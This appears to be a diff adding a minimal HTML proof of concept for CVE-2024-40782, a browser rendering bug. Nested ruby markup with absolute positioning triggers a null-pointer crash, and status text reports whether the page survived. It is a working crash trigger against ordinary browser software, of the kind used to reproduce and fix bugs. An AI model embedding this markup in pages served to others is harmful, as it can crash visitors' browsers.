@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html><head><title>v92a CVE-2024-40782 PoC1</title>
+<style>body{background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap}</style>
+</head><body>
+<div id="out"></div>
+<script>
+document.getElementById('out').textContent = 'BUILD:v92a CVE-2024-40782 PoC1 (128 byte minimal)\nLoading crash trigger...\n';
+</script>
+<!-- CVE-2024-40782: ruby + position:absolute + div continuation = nullptr in destroyAndCleanUpAnonymousWrappers -->
+<ruby style="position: absolute; left: -9999px;">
+  <rb><span>line-wrapped<div></div> base</span></rb>
+  <rt>annotation</rt>
+</ruby>
+<script>
+document.getElementById('out').textContent += 'If you see this, PoC1 did NOT crash.\n=== SURVIVED ===\n';
+</script>
+</body></html>
